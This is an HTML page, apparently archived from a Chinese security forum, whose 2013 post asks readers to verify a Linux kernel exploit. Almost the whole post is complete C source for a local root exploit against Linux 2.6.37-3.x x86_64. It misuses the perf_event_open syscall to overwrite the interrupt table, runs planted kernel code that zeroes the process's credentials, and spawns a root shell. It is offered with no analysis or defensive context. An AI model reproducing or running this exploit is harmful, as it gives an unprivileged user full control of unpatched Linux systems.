@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>linux 2.6.37-3.x.x x86_64 exp by sd 求鉴定下？</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>linux 2.6.37-3.x.x x86_64 exp by sd 求鉴定下？</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2013-05-15 20:13:49
+
+<br>
+
+浏览：4218
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">linux 2.6.37-3.x.x x86_64 exp by sd 求鉴定下？</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-15 20:13:49</span>
+<span class="meta_comments"><a href="articles-22852.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">4218</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div id="code0"><pre><code class="c">/*<br>
+ * linux 2.6.37-3.x.x x86_64, ~100 LOC<br>
+ * gcc-4.6 -O2 semtex.c &amp;&amp; ./a.out<br>
+ * 2010 [email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="4c3f280c2a392f273f2429293c62233e2b">[email&nbsp;protected]</a>[/email], salut!<br>
+ *<br>
+ * update may 2013:<br>
+ * seems like centos 2.6.32 backported the perf bug, lol.<br>
+ * jewgold to 115T6jzGrVMgQ2Nt1Wnua7Ch1EuL9WXT2g if you insist.<br>
+ */<br>
+<br>
+#define _GNU_SOURCE 1<br>
+#include &lt;stdint.h&gt;<br>
+#include &lt;stdio.h&gt;<br>
+#include &lt;stdlib.h&gt;<br>
+#include &lt;string.h&gt;<br>
+#include &lt;unistd.h&gt;<br>
+#include &lt;sys/mman.h&gt;<br>
+#include &lt;syscall.h&gt;<br>
+#include &lt;stdint.h&gt;<br>
+#include &lt;assert.h&gt;<br>
+<br>
+#define BASE&nbsp;&nbsp;0x380000000<br>
+#define SIZE&nbsp;&nbsp;0x010000000<br>
+#define KSIZE&nbsp;&nbsp;0x2000000<br>
+#define AB(x) ((uint64_t)((0xababababLL&lt;&lt;32)^((uint64_t)((x)*313337))))<br>
+<br>
+void fuck() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; int i,j,k;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint64_t uids[4] = { AB(2), AB(3), AB(4), AB(5) };<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint8_t *current = *(uint8_t **)(((uint64_t)uids) &amp; (-8192));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint64_t kbase = ((uint64_t)current)&gt;&gt;36;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint32_t *fixptr = (void*) AB(1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; *fixptr = -1;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for (i=0; i&lt;4000; i+=4) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; uint64_t *p = (void *)&amp;current[i];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; uint32_t *t = (void*) p[0];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ((p[0] != p[1]) || ((p[0]&gt;&gt;36) != kbase)) continue;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for (j=0; j&lt;20; j++) { for (k = 0; k &lt; 8; k++)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (((uint32_t*)uids)[k] != t[j+k]) goto next;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for (i = 0; i &lt; 8; i++) t[j+i] = 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for (i = 0; i &lt; 10; i++) t[j+9+i] = -1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return;<br>
+next:;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+void sheep(uint32_t off) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint64_t buf[10] = { 0x4800000001,off,0,0,0,0x300 };<br>
+&nbsp; &nbsp; &nbsp; &nbsp; int fd = syscall(298, buf, 0, -1, -1, 0);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; assert(!close(fd));<br>
+}<br>
+<br>
+<br>
+int&nbsp; &nbsp; &nbsp; &nbsp; main() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint64_t&nbsp;&nbsp;u,g,needle, kbase, *p; uint8_t *code;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; uint32_t *map, j = 5;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; int i;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; struct {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; uint16_t limit;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; uint64_t addr;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } __attribute__((packed)) idt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; assert((map = mmap((void*)BASE, SIZE, 3, 0x32, 0,0)) == (void*)BASE);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; memset(map, 0, SIZE);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; sheep(-1); sheep(-2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for (i = 0; i &lt; SIZE/4; i++) if (map[i]) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; assert(map[i+1]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; assert(i&lt;SIZE/4);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; asm ("sidt %0" : "=m" (idt));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; kbase = idt.addr &amp; 0xff000000;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; u = getuid(); g = getgid();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; assert((code = (void*)mmap((void*)kbase, KSIZE, 7, 0x32, 0, 0)) == (void*)kbase);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; memset(code, 0x90, KSIZE); code += KSIZE-1024; memcpy(code, &amp;fuck, 1024);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; memcpy(code-13,"\x0f\x01\xf8\xe8\5\0\0\0\x0f\x01\xf8\x48\xcf",<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; printf("2.6.37-3.x x86_64\[email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="0e607d6a4e687b6d657d666b6b7e20617c69">[email&nbsp;protected]</a>[/email] 2010\n") % 27);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; setresuid(u,u,u); setresgid(g,g,g);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while (j--) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; needle = AB(j+1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; assert(p = memmem(code, 1024, &amp;needle, 8));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (!p) continue;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; *p = j?((g&lt;&lt;32)|u):(idt.addr + 0x48);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; sheep(-i + (((idt.addr&amp;0xffffffff)-0x80000000)/4) + 16);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; asm("int $0x4");&nbsp; &nbsp; &nbsp; &nbsp; assert(!setuid(0));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return execl("/bin/bash", "-sh", NULL);<br>
+}</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
